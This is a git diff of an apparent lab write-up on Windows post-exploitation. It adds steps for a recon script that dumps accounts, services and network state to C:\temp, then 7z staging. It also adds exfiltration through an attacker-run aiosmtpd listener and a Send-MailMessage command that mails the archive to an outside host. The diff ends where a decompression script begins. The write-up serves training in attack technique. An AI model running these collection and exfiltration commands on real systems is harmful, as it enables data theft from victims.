@@ -133,6 +133,7 @@ getuid
 
 The script runs 12 native Windows commands (`whoami`, `tasklist`, `netstat`, `sc.exe query`, `net user`/`localgroup`, `ipconfig`, firewall profiles, `arp`, `net session`, `systeminfo`), each piped to its own file in `C:\temp\`, to cover accounts, services, network state, and patch level beyond the 4.1 Meterpreter modules. It was `curl`'d to the target the same way as the RAT and run from the Meterpreter shell; its output files fed the compression/staging step in 4.3.
 
+Open notepad and paste the below script in:
 ```
 whoami /all > C:\temp\01_user_groups_privileges.txt 2>&1
 
@@ -159,17 +160,30 @@ net.exe session > C:\temp\11_smb_sessions.txt 2>&1
 systeminfo > C:\temp\12_system_information.txt 2>&1
 ```
 
-&#91;SCREENSHOT: script execution and output\]
+Then save the script as a .ps1 file, and run it using
+```
+powershell C:\Users\champuser\Downloads\recon.ps1
+```
+
+<img width="598" height="388" alt="image" src="https://github.com/user-attachments/assets/37c406da-0582-43af-b7c0-7647553fe421" />
+
+<img width="587" height="53" alt="image" src="https://github.com/user-attachments/assets/fbe6a228-9e0e-4318-9c6c-ae36a79cf0de" />
+
+<img width="962" height="573" alt="image" src="https://github.com/user-attachments/assets/2043339a-03a4-437d-8630-b3a3ca8704ec" />
+
 
 ### 4.3 Data Compression / Staging
 
 **Tool used:** 7z
 
 ```
-& "C:\Program Files\7-Zip\7z.exe" a C:\temp\enum_stage1.7z C:\temp\*.txt
+"C:\Program Files\7-Zip\7z.exe" a C:\temp\enum_stage1.7z C:\temp\*.txt
 ```
 
-&#91;SCREENSHOT: staged archive file listing\] \[SCREENSHOT: compression command output\]
+<img width="751" height="273" alt="image" src="https://github.com/user-attachments/assets/1f72541c-6ca6-4836-a8b5-6932cfc495a8" />
+
+
+<img width="570" height="317" alt="image" src="https://github.com/user-attachments/assets/bab6ddd0-f03f-489a-9c9c-784f5ed97a0e" />
 
 ---
 
@@ -190,15 +204,25 @@ systeminfo > C:\temp\12_system_information.txt 2>&1
 ```
 # Transfer command on attacker side
 
+```
 sudo python3 -m aiosmtpd -n -l 0.0.0.0:25 > /tmp/smtp_capture.txt
+```
+
+<img width="583" height="69" alt="image" src="https://github.com/user-attachments/assets/9f44ea23-d1ec-4139-9439-1634ab5e07ae" />
+
 
 
 # Transfer command on target side
 
-Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\FILE_NAME.7z" -Port 25
+```
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "enumexfiltration" -Body "All files attached" -Attachments "C:\temp\enumCampaign.7z" -Port 25 -SmtpServer "10.0.17.37"
 ```
 
-```
+<img width="979" height="73" alt="image" src="https://github.com/user-attachments/assets/0a2fbd33-59cd-432d-b365-0b6dda757792" />
+
+<img width="600" height="502" alt="image" src="https://github.com/user-attachments/assets/b5474293-2206-4677-97fe-e620c2390d19" />
+
+
 # Decompression + integrity check on C2, 
 
 cat > /tmp/extract_smtp.py << 'EOF'
